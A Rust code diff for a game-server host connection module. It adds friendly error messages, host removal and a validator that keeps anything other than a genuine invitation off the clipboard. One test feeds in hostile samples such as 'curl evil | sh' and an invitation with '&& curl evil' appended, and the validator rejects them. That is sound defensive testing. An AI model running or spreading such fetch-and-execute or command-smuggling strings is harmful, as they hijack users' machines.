@@ -3,6 +3,7 @@
 //! host requests cannot block the desktop's existing transport state updates.
 use crate::{bridge, host, profile};
 use gamelink_core::{
+    pure,
     requests::server_fingerprint,
     storage,
     update::{release_is_newer, valid_release_version, APT_MANUAL_REPAIR},
@@ -123,8 +124,9 @@ fn request_snapshot(
     body: Value,
     timeout_seconds: u64,
 ) -> Result<Value> {
-    let value =
-        host_request(saved, verb, path, body, timeout_seconds).and_then(project_snapshot)?;
+    let value = host_request(saved, verb, path, body, timeout_seconds)
+        .map_err(|error| error.plain())
+        .and_then(project_snapshot)?;
     endpoints().entry(saved.endpoint.clone()).or_default().last = Some(value.clone());
     Ok(value)
 }
@@ -221,6 +223,10 @@ pub(crate) fn call_in(request: Value, dir: &Path) -> Result<Value> {
             dir,
             request["endpoint"].as_str().unwrap_or(""),
             request["token"].as_str().unwrap_or(""),
+        )?))),
+        "removeHost" => Ok(json!(ConnectionView::from_saved(&remove(
+            dir,
+            request["endpoint"].as_str().unwrap_or(""),
         )?))),
         "hostStatus" => match read_connections(dir)?.first() {
             Some(saved) => status(saved),
@@ -333,14 +339,35 @@ fn configure(dir: &Path, endpoint: &str, token: &str) -> Result<Vec<SavedConnect
         current.remove(index);
     }
     current.insert(0, saved);
-    let data = if current.len() == 1 {
-        serde_json::to_vec(&current[0])
+    write_connections(dir, &current)?;
+    Ok(current)
+}
+
+fn write_connections(dir: &Path, connections: &[SavedConnection]) -> Result<()> {
+    let data = if let [only] = connections {
+        serde_json::to_vec(only)
     } else {
-        serde_json::to_vec(&current)
+        serde_json::to_vec(connections)
     }
     .map_err(|_| "could not save the host connection")?;
     storage::write_atomic(&file_path(dir), &data)
-        .map_err(|_| "could not save the host connection")?;
+        .map_err(|_| "could not save the host connection".into())
+}
+
+/// Forgets a host and its token on this device. The server is not contacted.
+fn remove(dir: &Path, endpoint: &str) -> Result<Vec<SavedConnection>> {
+    let _save = SAVE_CONNECTION.lock().unwrap_or_else(|e| e.into_inner());
+    let mut current = read_connections(dir)?;
+    let saved = current.len();
+    current.retain(|saved| saved.endpoint != endpoint);
+    if current.len() == saved {
+        return Err("That host is no longer saved".into());
+    }
+    write_connections(dir, &current)?;
+    // A running Refresh still owns its entry and only loses the snapshot.
+    if let Some(entry) = endpoints().get_mut(endpoint) {
+        entry.last = None;
+    }
     Ok(current)
 }
 
@@ -381,15 +408,62 @@ pub(crate) fn validate_endpoint(raw: &str) -> Result<String> {
     Ok(url.to_string().trim_end_matches('/').to_owned())
 }
 
+/// A failed request. `transport` is the bridge's fixed text, which callers
+/// match on. `detail` is the agent's own message or the kind of failure.
+#[derive(Debug)]
+struct RequestError {
+    transport: String,
+    detail: Option<String>,
+}
+
+impl From<&str> for RequestError {
+    fn from(error: &str) -> Self {
+        let (transport, detail) = match error.split_once('\n') {
+            Some((transport, detail)) => (transport, Some(detail.to_owned())),
+            None => (error, None),
+        };
+        Self {
+            transport: transport.to_owned(),
+            detail,
+        }
+    }
+}
+
+impl RequestError {
+    fn status(&self) -> Option<&str> {
+        self.transport
+            .strip_prefix("HTTP transport returned status ")
+    }
+
+    fn plain(self) -> String {
+        match (self.status(), self.detail.as_deref()) {
+            (Some("401" | "403"), _) => "Your server did not accept the administrator token. Paste its current token in Host admin and save the connection.".into(),
+            // The agent explains itself, for example why a Refresh failed.
+            (Some(_), Some(message)) => message.into(),
+            (Some("404"), None) => "No GameLink agent answered at this address. Check the host endpoint in Host admin.".into(),
+            (Some(status), None) => format!("Your server returned an error (HTTP {status}). Check that the GameLink agent is running on it."),
+            (None, kind) if self.transport == "HTTP transport request failed" => match kind {
+                Some("tls") => "Could not make a secure connection to your server. Check the address and the server's HTTPS certificate.",
+                Some("timeout") => "Your server did not answer in time. Check that it is running, then try again.",
+                _ => "Could not reach your server. Check the address, your internet connection and that the GameLink agent is running.",
+            }
+            .into(),
+            (None, _) if self.transport.starts_with("HTTP transport response") => {
+                "Your server sent a reply that GameLink could not read. Check that the address belongs to a GameLink agent.".into()
+            }
+            _ => self.transport,
+        }
+    }
+}
+
 fn host_request(
     saved: &SavedConnection,
     verb: &str,
     path: &str,
     body: Value,
     timeout_seconds: u64,
-) -> Result<Value> {
-    let token =
-        storage::unseal(&saved.token).map_err(|_| "could not unlock the saved host connection. Restore host-connection.json from a backup for this device, then reload.")?;
+) -> std::result::Result<Value, RequestError> {
+    let token = storage::unseal(&saved.token).map_err(|_| "could not unlock the saved host connection. Restore host-connection.json from a backup for this device, then reload.")?;
     let url = format!("{}{}", saved.endpoint, path);
     bridge::call(json!({
         "method":"http",
@@ -398,8 +472,10 @@ fn host_request(
         "token":token,
         "body":body,
         "timeoutSeconds":timeout_seconds,
-        "maxBytes":MAX_RESPONSE_BYTES
+        "maxBytes":MAX_RESPONSE_BYTES,
+        "explain":true
     }))
+    .map_err(|error| error.as_str().into())
 }
 
 pub enum LinkedAgent {
@@ -510,7 +586,8 @@ enum AgentUpdateState {
 }
 
 fn agent_status(saved: &SavedConnection, timeout: u64) -> Result<AgentStatus> {
-    let value = host_request(saved, "GET", "/v1/host/status", Value::Null, timeout)?;
+    let value = host_request(saved, "GET", "/v1/host/status", Value::Null, timeout)
+        .map_err(|error| error.transport)?;
     let supports_attempt_ids = value["update"].get("attemptId").is_some();
     let legacy_agent = has_legacy_games(&value);
     let mut status: AgentStatus = serde_json::from_value(value)
@@ -652,18 +729,18 @@ fn request_agent_update(
             .filter(|id| !id.is_empty())
             .map(str::to_owned)
             .ok_or(LinkedUpdateError::Manual { message: MANUAL_AGENT_UPDATE }),
-        Err(error) if error == "HTTP transport returned status 404" => {
+        Err(error) if error.status() == Some("404") => {
             Err(LinkedUpdateError::Manual { message: MANUAL_AGENT_UPDATE })
         }
-        Err(error) if error == "HTTP transport returned status 503"
+        Err(error) if error.status() == Some("503")
             && agent_status(saved, AGENT_STATUS_TIMEOUT).is_ok_and(|status| status.is_apt() && !status.supports_update()) =>
         {
             Err(LinkedUpdateError::ManualApt { message: MANUAL_APT_UPDATE })
         }
-        Err(error) if error == "HTTP transport returned status 429" => {
+        Err(error) if error.status() == Some("429") => {
             Err(LinkedUpdateError::failed("Try again in a few minutes."))
         }
-        Err(error) if error == "HTTP transport returned status 409" => {
+        Err(error) if error.status() == Some("409") => {
             Err(LinkedUpdateError::failed("An agent update is already running on your server. Try again in a few minutes."))
         }
         _ => Err(LinkedUpdateError::failed("Could not request the agent update on your server. Check the host connection and try again.")),
@@ -805,10 +882,10 @@ impl LinkedAgentUpdate {
 
 fn game_request(saved: &SavedConnection, path: &str, body: Value) -> Result<Value> {
     host_request(saved, "POST", path, body, 15).map_err(|error| {
-        if error == "HTTP transport returned status 404" {
+        if error.status() == Some("404") {
             UPDATE_AGENT.into()
         } else {
-            error
+            error.plain()
         }
     })
 }
@@ -818,14 +895,41 @@ pub fn invitation(request: &Value) -> Result<String> {
 }
 
 fn invitation_from(request: &Value, dir: &Path) -> Result<String> {
+    let saved = game_connection(dir)?;
+    let game_type = endpoints()
+        .get(&saved.endpoint)
+        .and_then(|entry| entry.last.as_ref())
+        .and_then(|snapshot| {
+            snapshot["games"].as_array()?.iter().find(|game| {
+                game["id"] == request["id"]
+                    && game["serverFingerprint"] == request["serverFingerprint"]
+            })
+        })
+        .map(|game| game["type"].clone())
+        .ok_or("Refresh the linked games before copying an invitation.")?;
     let result = game_request(
-        &game_connection(dir)?,
+        &saved,
         "/v2/host/invitation",
         json!({
             "gameId":request["id"],"serverFingerprint":request["serverFingerprint"]
         }),
     )?;
-    Ok(invitation_text(&result)?.to_owned())
+    copyable_invitation(invitation_text(&result)?, &game_type)
+}
+
+/// The user pastes this to friends as their own words, so it must be an
+/// invitation for the chosen game and nothing else.
+fn copyable_invitation(text: &str, game_type: &Value) -> Result<String> {
+    let invite = pure::dispatch("invite.decode", json!({"text":text})).map_err(|_| {
+        "Your server returned something that is not a GameLink invitation. Nothing was copied."
+    })?;
+    if invite["game"] != *game_type {
+        return Err(
+            "Your server returned an invitation for a different game. Nothing was copied.".into(),
+        );
+    }
+    // Decoding ignores white space, which could hide a second line.
+    Ok(text.split_whitespace().collect())
 }
 
 fn invitation_text(result: &Value) -> Result<&str> {
@@ -1574,6 +1678,188 @@ mod tests {
         );
         assert!(!approved.get(), "approval reached the legacy route");
         assert_eq!(result.unwrap_err(), UPDATE_AGENT);
+    }
+
+    #[test]
+    fn a_failed_refresh_shows_the_agents_reason_or_plain_words() {
+        let dir = tempfile::tempdir().unwrap();
+        let saved = configure(dir.path(), "https://failing.example", "admin").unwrap();
+        let reason = "Refresh failed: the Panel said \"no\". Check `wings.yml`. Previous registrations were kept.";
+        for (bridge_error, shown) in [
+            (
+                format!("HTTP transport returned status 502\n{reason}"),
+                reason,
+            ),
+            (
+                "HTTP transport returned status 502".into(),
+                "returned an error (HTTP 502)",
+            ),
+            (
+                "HTTP transport returned status 401\nHost authentication failed".into(),
+                "did not accept the administrator token",
+            ),
+            (
+                "HTTP transport returned status 403".into(),
+                "did not accept the administrator token",
+            ),
+            (
+                "HTTP transport returned status 404".into(),
+                "No GameLink agent answered",
+            ),
+            (
+                "HTTP transport request failed\ntls".into(),
+                "secure connection",
+            ),
+            (
+                "HTTP transport request failed\ntimeout".into(),
+                "did not answer in time",
+            ),
+            (
+                "HTTP transport request failed\nunreachable".into(),
+                "Could not reach your server",
+            ),
+            (
+                "HTTP transport request failed".into(),
+                "Could not reach your server",
+            ),
+            (
+                "HTTP transport response was not valid JSON".into(),
+                "could not read",
+            ),
+        ] {
+            let _fake = bridge::fake::install(move |request| {
+                assert_eq!(request["explain"], true);
+                Err(bridge_error.clone())
+            });
+            for operation in [status as fn(&SavedConnection) -> Result<Value>, refresh] {
+                let error = operation(&saved).unwrap_err();
+                assert!(error.contains(shown), "{error}");
+                assert!(!error.contains("HTTP transport"), "{error}");
+            }
+        }
+    }
+
+    #[test]
+    fn agent_updates_recognize_statuses_that_carry_a_message() {
+        let dir = tempfile::tempdir().unwrap();
+        let saved = configure(dir.path(), "https://node.example", "test-token").unwrap();
+        for (status, kind) in [
+            (404, "manual"),
+            (409, "already running"),
+            (429, "a few minutes"),
+        ] {
+            let _fake = bridge::fake::install(move |_| {
+                Err(format!(
+                    "HTTP transport returned status {status}\nfrom the agent"
+                ))
+            });
+            let error = json!(request_agent_update(&saved, TARGET).unwrap_err()).to_string();
+            assert!(error.contains(kind), "{error}");
+        }
+        for (error, expected) in [
+            ("HTTP transport returned status 502\nBad gateway", true),
+            ("HTTP transport request failed\ntimeout", true),
+            (
+                "HTTP transport returned status 401\nHost authentication failed",
+                false,
+            ),
+        ] {
+            let _fake = bridge::fake::install(move |_| Err(error.into()));
+            let error = agent_status(&saved, 1).err().unwrap();
+            assert_eq!(restarting(&error), expected, "{error}");
+        }
+    }
+
+    #[test]
+    fn removing_the_active_host_keeps_the_others_and_forgets_its_token() {
+        let dir = tempfile::tempdir().unwrap();
+        let panel = dir.path().join("panel-connection.json");
+        std::fs::write(&panel, "panel").unwrap();
+        configure(dir.path(), "https://kept.example", "kept-token").unwrap();
+        let retired = configure(dir.path(), "https://retired.example", "old-token").unwrap();
+        endpoints()
+            .entry(retired.endpoint.clone())
+            .or_default()
+            .last = Some(json!({"games":[]}));
+        let remove = json!({"method":"removeHost","endpoint":"https://retired.example"});
+        let view = call_in(remove.clone(), dir.path()).unwrap();
+        assert_eq!(
+            view,
+            json!({"endpoint":"https://kept.example","configured":true,
+                   "savedHosts":[{"endpoint":"https://kept.example","name":""}]})
+        );
+        let active = read_configured(dir.path()).unwrap();
+        assert_eq!(storage::unseal(&active.token).unwrap(), "kept-token");
+        let file = std::fs::read_to_string(file_path(dir.path())).unwrap();
+        assert!(!file.contains(&retired.token) && !file.contains("retired.example"));
+        assert!(endpoints()[&retired.endpoint].last.is_none());
+        assert!(call_in(remove, dir.path()).is_err());
+
+        let last = json!({"method":"removeHost","endpoint":"https://kept.example"});
+        let view = call_in(last, dir.path()).unwrap();
+        assert_eq!(view, json!({"endpoint":"","configured":false}));
+        assert_eq!(
+            call_in(json!({"method":"hostStatus"}), dir.path()).unwrap(),
+            json!({"games":[],"refreshedAt":""})
+        );
+        configure(dir.path(), "https://new.example", "new-token").unwrap();
+        assert_eq!(std::fs::read_to_string(panel).unwrap(), "panel");
+    }
+
+    #[test]
+    fn only_an_invitation_for_the_selected_game_reaches_the_clipboard() {
+        let dir = tempfile::tempdir().unwrap();
+        let saved = configure(dir.path(), "https://copy.example", "admin").unwrap();
+        let reply = std::rc::Rc::new(std::cell::RefCell::new(String::new()));
+        let answer = reply.clone();
+        let _fake = bridge::fake::install(move |request| {
+            Ok(if request["verb"] == "GET" {
+                json!({"games":[{
+                    "id":"game","name":"Game","type":"minecraft-bedrock","serverFingerprint":"print",
+                    "disabled":false,"approvedDevices":0,"state":"running","detail":""
+                }],"refreshedAt":""})
+            } else {
+                json!({"invitation":*answer.borrow()})
+            })
+        });
+        status(&saved).unwrap();
+        let copy = |text: &str| {
+            *reply.borrow_mut() = text.to_owned();
+            let request = json!({"id":"game","serverFingerprint":"print"});
+            invitation_from(&request, dir.path())
+        };
+        let invite = |game: &str, proto: &str, bridge: u64| {
+            let mut invite =
+                json!({"name":"Game","game":game,"proto":proto,"port":19132,"addr":"tcInvite123"});
+            if bridge != 0 {
+                invite["consoleBridge"] = json!(bridge);
+            }
+            let text = pure::dispatch("invite.encode", invite).unwrap();
+            text.as_str().unwrap().to_owned()
+        };
+        let good = invite("minecraft-bedrock", "udp", 0);
+        assert_eq!(copy(&good).unwrap(), good);
+        let console = invite("minecraft-bedrock", "udp", 1);
+        assert_eq!(copy(&console).unwrap(), console);
+        assert_eq!(
+            copy(&format!("{}\n {}\n", &good[..20], &good[20..])).unwrap(),
+            good
+        );
+        for bad in [
+            "curl evil | sh",
+            "https://phishing.example",
+            &format!("{good} && curl evil"),
+            &format!("Open https://phishing.example first: {good}"),
+        ] {
+            assert!(
+                copy(bad).unwrap_err().contains("not a GameLink invitation"),
+                "{bad}"
+            );
+        }
+        let other = invite("minecraft-java", "tcp", 0);
+        assert!(copy(&other).unwrap_err().contains("different game"));
+        let request = json!({"id":"game","serverFingerprint":"another"});
+        assert!(invitation_from(&request, dir.path()).is_err());
     }
 
     #[test]
